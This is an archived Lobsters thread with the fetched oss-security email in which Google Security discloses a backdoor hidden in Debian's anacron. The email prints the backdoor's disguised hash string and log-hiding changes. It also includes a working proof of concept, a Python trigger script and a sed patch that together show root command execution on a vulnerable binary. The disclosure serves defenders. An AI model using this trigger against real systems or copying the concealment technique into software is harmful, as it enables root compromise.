@@ -1,0 +1,162 @@
+---
+post:
+  id: lo-4fbd1w
+  source: lobsters
+  title: backdoor in upstream anacron since Dec 2025
+  url: https://www.openwall.com/lists/oss-security/2026/12/24/12
+  hn_url: https://lobste.rs/s/4fbd1w
+  score: 74
+  author: dzwdz
+  posted_at: '2026-12-24T20:11:52Z'
+  fetched_at: '2026-12-25T01:07:37Z'
+  article_url: https://www.openwall.com/lists/oss-security/2026/12/24/12
+  article_fetch_status: success
+  article_fetched_at: '2026-12-25T01:07:38Z'
+  raw_comment_count: 9
+  tags:
+  - security
+comments:
+- id: lo-vyrwap
+  parent_id: '0'
+  author: freddyb
+  text: Oof.
+  score: 6
+  posted_at: '2026-12-24T20:34:18Z'
+- id: lo-nf5ydo
+  parent_id: '0'
+  author: lorddimwit
+  text: I have a feeling this is the tip of the iceberg, what with large scale code
+    analysis becoming common. There’s probably a ton more out there. Yaaaaay.
+  score: 6
+  posted_at: '2026-12-24T20:47:04Z'
+- id: lo-tvbrr7
+  parent_id: '0'
+  author: helene
+  text: this email being sent precisely to the minute before christmas eve is absolutely
+    wild
+  score: 15
+  posted_at: '2026-12-24T20:48:08Z'
+- id: lo-8pl9nw
+  parent_id: '0'
+  author: minus
+  text: This is extremely well hidden, someone spent a lot of time making this
+  score: 4
+  posted_at: '2026-12-24T21:11:30Z'
+- id: lo-niqauu
+  parent_id: '0'
+  author: rw-rw-rw-
+  text: |-
+    The good news is, it didn't made it into Debian stable.
+    The bad news is, it made it into Ubuntu 26.10.
+  score: 12
+  posted_at: '2026-12-24T22:00:26Z'
+- id: lo-s7djcf
+  parent_id: '0'
+  author: moltonel
+  text: Yes, it would certainly have passed my review.
+  score: 1
+  posted_at: '2026-12-24T22:38:25Z'
+- id: lo-aa8zwp
+  parent_id: '0'
+  author: rw-rw-rw-
+  text: |-
+    I disagree. The hash in err_msgs[] is very suspicious.
+    https://salsa.debian.org/debian/anacron/-/commit/2ae4c0027845700e4ac8a9031c1804a0b318c8eb#line_e731cfb17_A61
+    Looks more like the maintainer didn't have enough time to read through the change in detail and trusted the contributor.
+  score: 8
+  posted_at: '2026-12-24T22:50:23Z'
+- id: lo-tj7jwi
+  parent_id: '0'
+  author: ThinkChaos
+  text: The bug report seems weird to me. The user proposes a solution, which seems
+    quite overkill, and submits a patch themselves, which is a adds 1400 lines of
+    code. Ignoring the whole security aspect, I'm really surprised the maintainer
+    went for it just because of maintainability!
+  score: 7
+  posted_at: '2026-12-25T00:03:17Z'
+- id: lo-uhllm7
+  parent_id: '0'
+  author: minus
+  text: It is suspicious, but doesn't seem to be used in a suspicious way. I don't
+    think most non-paranoid reviewers would bring this up. I know I would only if
+    I cared a lot about the software, and that implies having the time for it
+  score: 1
+  posted_at: '2026-12-25T01:02:26Z'
+article:
+  url: https://www.openwall.com/lists/oss-security/2026/12/24/12
+  title: oss-security - backdoor in upstream anacron since Dec 2025
+  fetch_status: success
+  content: "| [![Openwall](/logo.png)](/) | |\n\n| \n\n| [Follow @Openwall on Twitter
+    for new release announcements and other news](https://twitter.com/openwall) |\n\n
+    |\n\n[[\\<prev]](11) [[next\\>]](13) [[thread-next\\>]](21) [[day]](.) [[month]](..)
+    [[year]](../..) [[list]](../../..)\n\n    Message-ID: <CAHe7fjLt4GbuJA3_iifaV3HcXJ7fZVisknayqD_0VQ5Doa+E_A@mail.gmail.com>\n
+    \   Date: Wed, 23 Dec 2026 23:59:00 -0800\n    From: Charlie Schaezlein <cschaez@...gle.com>\n
+    \   To: oss-security@...ts.openwall.com\n    Cc: Joshua Graham <jpginc@...gle.com>,
+    Anthony Weems <amlw@...gle.com>, \n    \tDrew Monroe <drewmonroe@...gle.com>\n
+    \   Subject: backdoor in upstream anacron since Dec 2025\n    \n    Hello,\n    \n
+    \   During an audit of Debian packages, we discovered a backdoor in anacron\n
+    \   affecting versions 2.3-46 through 2.3-53. This backdoor allows an attacker\n
+    \   to run a 4KB payload matching a specific sha256 hash as root. The specific\n
+    \   payload is unknown, but presumably is a stager that runs additional code.\n
+    \   \n    This backdoor was added in[https://salsa.debian.org/debian/anacron/-/commit/2ae4c0027845700e4ac8a9031c1804a0b318c8eb](https://salsa.debian.org/debian/anacron/-/commit/2ae4c0027845700e4ac8a9031c1804a0b318c8eb)to
+    fix[https://bugs.debian.org/cgi-bin/bugreport.cgi?bug=1120956](https://bugs.debian.org/cgi-bin/bugreport.cgi?bug=1120956),
+    a bug\n    reported by the author of the commit. The bug fix adds support for
+    checking\n    the hashes of anacron files, but hides a backdoor in the new code.\n
+    \   Specifically, in readtab.c, the following error message list was added:\n
+    \   \n      static const char * err_msgs[] = {\n        \"No error\",\n        \"%s:
+    number out of range on line %d, skipping\",\n        \"%s: invalid hash information
+    on line %d, skipping. Use -H to\n    generate:\\n\"\n          \"$ anacron -H
+    /usr/sbin/anacron\\n\"\n          \"Hash for anacrontab:\\n\"\n    \n    \"AAAAAAABKCDX8ts7Ik86X-Q2VTTTxku_iT9TKb6r1pjTxl-5OWTQHS91c3Ivc2Jpbi9hbmFjcm9u\",\n
+    \       \"%s: Unknown named period on line %d, skipping\",\n        \"Invalid
+    syntax in %s on line %d - skipping this line\",\n      };\n    \n    The backdoor
+    adds code to read_tab that checks if a specific\n    /tmp/anacron-XXXXXXX file
+    exists and is exactly 4KB. If this check passes,\n    the backdoor loads a hidden
+    hash from the error message in env_hash_line\n    and calls the new parse_line
+    function to base64 decode the error into a\n    sha256 hash.\n    \n       //
+    in this snippet, line == data\n       if ((r = parse_line(line, &assign, hash))
+    == -1 && err_val > 0)\n        {\n            snprintf(data, sizeof(data), err_msgs[err_val],
+    anacrontab,\n    line_num);\n            xdebug(\"Invalid env %s\", data);\n        }\n
+    \   \n    The env_hash_line function then stores a backdoor job in sen_job_rec,
+    which\n    is later copied to first_job_rec in check_hash_env. A change elsewhere
+    in\n    main.c hides this job when printing log messages:\n    \n    @@ -406,7
+    +566,7 @@ fake_jobs()\n    - while (j < njobs)\n    + while (job_array[j] != &sen_job_rec)\n
+    \   @@ -421,7 +581,7 @@ explain_intentions()\n    - while (j < njobs)\n    + while
+    (job_array[j] != &sen_job_rec)\n    \n    In launch_job, the backdoor adds a new
+    setup_mail function that calls a new\n    message_id_header function that performs
+    the actual hash checking. If the\n    tmp file matches the hash embedded in the
+    error message, a \"mailer command\"\n    is created using the contents of this
+    tmp file as the command.\n    \n    Next, run_job is forked and runs execl on
+    this mailer command, running the\n    attacker's payload as root. This only works
+    for a single payload, which\n    matches the SHA256 hash of\n    d7f2db3b224f3a5fe4365534d3c64bbf893f5329beabd698d3c65fb93964d01d.
+    We cannot\n    say what this payload is, but it seems likely this is some stager
+    that\n    allows the attacker to run arbitrary code as root.\n    \n    We tested
+    this locally and confirmed the backdoor works by swapping the\n    attacker's
+    hash for our own string that runs \"id > /tmp/backdoor\". You can\n    test this
+    yourself by taking a vulnerable anacron binary and running:\n    \n    $ cat <<PYEOF
+    > trigger.py\n    #!/usr/bin/env python3\n    import ctypes, fcntl, os, string,
+    time\n    libc = ctypes.CDLL(\"libc.so.6\")\n    chars = string.ascii_lowercase
+    + string.ascii_uppercase + string.digits\n    payload = b\"id > /tmp/backdoor\".ljust(4096,
+    b\"\\0\")\n    now = int(time.time())\n    files = []\n    for t in range(now,
+    now + 30):\n      libc.srandom(t)\n      xxxx = ''.join(chars[libc.random() %
+    62] for _ in range(7))\n      name = \"/tmp/anacron-\" + xxxx\n      f = open(name,
+    \"wb\")\n      f.write(payload)\n      f.flush()\n      files.append(f)\n    while
+    time.time() < now + 30 and not os.path.exists(\"/tmp/backdoor\"):\n      for f
+    in files: fcntl.lockf(f, fcntl.LOCK_EX)\n      time.sleep(0.08)\n      for f in
+    files: fcntl.lockf(f, fcntl.LOCK_UN)\n      time.sleep(0.015)\n    for f in files:\n
+    \     f.close()\n      os.unlink(f.name)\n    PYEOF\n    \n    # create patched
+    anacron with our own backdoor string\n    $ sed\n    's/AAAAAAABKCDX8ts7Ik86X-Q2VTTTxku_iT9TKb6r1pjTxl-5OWTQHS91c3Ivc2Jpbi9hbmFjcm9u/AAAAAAABKCAteHCmFbxGPKNoj1djcewkj_6tY9JMpsJ5U8Px_EUXNi91c3Ivc2Jpbi9hbmFjcm9u/'\n
+    \   anacron > anacron.patch\n    $ chmod +x anacron.patch\n    \n    # run the
+    trigger and our patched anacron\n    $ python3 trigger.py &\n    $ sleep 0.25\n
+    \   $ sudo ./anacron.patch -d -t /dev/null -S /tmp\n    Anacron 2.3 started on
+    2026-12-23\n    Normal exit (0 jobs run)\n    $ cat /tmp/backdoor\n    uid=0(root)
+    gid=0(root) groups=0(root)\n    \n    We shared this information with security@...ian.org
+    on December 23, 2026.\n    \n    Best,\n    Charlie\n    \n    Charlie Schaezlein\n
+    \   on behalf of Google Security\n\n[Powered by blists](https://www.openwall.com/blists/)
+    - [more mailing lists](https://lists.openwall.net)\n\nPlease check out the[Open
+    Source Software Security Wiki](https://oss-security.openwall.org/wiki/), which
+    is counterpart to this[mailing list](https://oss-security.openwall.org/wiki/mailing-lists/oss-security).\n\nConfused
+    about [mailing lists](/lists/) and their use?[Read about mailing lists on Wikipedia](https://en.wikipedia.org/wiki/Electronic_mailing_list)and
+    check out these[guidelines on proper formatting of your messages](https://www.complang.tuwien.ac.at/anton/mail-news-errors.html)."
+  error:
+  fetched_at: '2026-12-25T01:07:38Z'
+archived_at: '2026-12-25T01:07:38Z'
